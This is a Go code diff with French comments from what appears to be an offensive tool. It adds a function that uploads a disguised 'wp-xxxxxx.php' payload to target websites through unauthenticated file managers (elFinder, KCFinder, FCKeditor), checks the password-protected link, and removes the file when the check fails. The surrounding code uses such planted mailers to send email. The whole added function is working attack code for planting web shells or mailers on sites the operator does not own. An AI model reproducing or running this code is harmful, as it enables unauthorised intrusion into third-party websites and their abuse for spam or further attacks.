@@ -180,6 +180,41 @@ func SupprimerPUT(cible, chemin string) {
 }
 
 // Envoyer déclenche un envoi via le lien d'un mailer déployé.
+// DeployerEndpoint depose la charge utile via un gestionnaire de fichiers
+// (elFinder, KCFinder, FCKeditor), sans aucun identifiant.
+func DeployerEndpoint(ctx context.Context, cible, chemin, typeVecteur string) (string, error) {
+	motDePasse := MotDePasse()
+	nom := "wp-" + strings.ToLower(motDePasse[:6]) + ".php"
+	var derniere error
+	for _, schema := range []string{"https", "http"} {
+		adresse := schema + "://" + cible + chemin
+		depose, err := upload.DeposerEndpoint(ctx, typeVecteur, adresse, nom, Charge(motDePasse))
+		if err != nil {
+			derniere = err
+			continue
+		}
+		if !strings.HasPrefix(depose, "/") {
+			depose = "/" + depose
+		}
+		lien := schema + "://" + cible + depose + "?pass=" + url.QueryEscape(motDePasse)
+		if err := verifier(ctx, lien); err != nil {
+			derniere = err
+			upload.SupprimerEndpoint(cible, depose, typeVecteur)
+			continue
+		}
+		return lien, nil
+	}
+	return "", fmt.Errorf("depot %s impossible: %w", typeVecteur, derniere)
+}
+
+// SupprimerEndpoint retire un depot fait par un gestionnaire de fichiers.
+func SupprimerEndpoint(cible, chemin, typeVecteur string) {
+	if chemin == "" {
+		return
+	}
+	upload.SupprimerEndpoint(cible, chemin, typeVecteur)
+}
+
 func Envoyer(ctx context.Context, lien, de, vers, sujet, corps string) (string, error) {
 	cible, err := url.Parse(lien)
 	if err != nil {
